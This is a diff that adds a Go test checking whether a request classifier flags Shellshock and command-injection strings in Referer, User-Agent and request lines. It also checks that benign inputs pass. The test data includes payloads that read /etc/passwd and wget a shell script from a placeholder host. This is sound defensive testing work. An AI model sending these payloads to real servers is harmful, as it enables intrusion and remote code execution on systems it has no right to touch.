@@ -36,3 +36,24 @@ func TestBotAndUA(t *testing.T) {
 		t.Error("CheckUA misclassified")
 	}
 }
+
+func TestHeaderInjection(t *testing.T) {
+	if CheckReferer("() { ignored; }; echo; /bin/cat /etc/passwd")&CmdInjection == 0 {
+		t.Error("shellshock in referer not detected")
+	}
+	if CheckReferer("https://example.org/page?q=1") != 0 || CheckReferer("-") != 0 {
+		t.Error("benign referer flagged")
+	}
+	if CheckUA("() { :; }; /bin/bash -c \"wget http://x/y.sh\"")&CmdInjection == 0 {
+		t.Error("shellshock in UA not detected")
+	}
+	if CheckUA("curl/8.4.0") != 0 || CheckUA("Mozilla/5.0 (Windows NT 10.0) Chrome/143") != 0 {
+		t.Error("benign UA flagged")
+	}
+	if CheckRequest("GET /cgi-bin/luci/;stok=/locale?country=$(wget%20http://x/s) HTTP/1.1")&CmdInjection == 0 {
+		t.Error("command injection in request not detected")
+	}
+	if CheckRequest("GET /wp-login.php HTTP/1.1") != Probe {
+		t.Error("probe not detected")
+	}
+}
